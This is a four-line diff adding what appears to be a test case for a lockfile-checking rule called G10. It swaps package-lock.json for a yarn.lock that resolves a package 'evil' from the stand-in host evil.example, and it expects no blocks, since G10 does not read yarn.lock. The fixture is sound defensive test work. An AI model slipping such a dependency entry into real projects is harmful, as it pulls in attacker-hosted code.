@@ -1,0 +1,4 @@
+why: "Package-lock.json removed, yarn.lock added (not read by G10)."
+base: {"package-lock.json": "{\"lockfileVersion\": 3, \"packages\": {\"\": {}}}\n"}
+head: {"package-lock.json": null, "yarn.lock": "evil@1.0.0:\n  resolved \"https://evil.example/evil.tgz\"\n"}
+expect: {"level": "judged", "blocks": []}
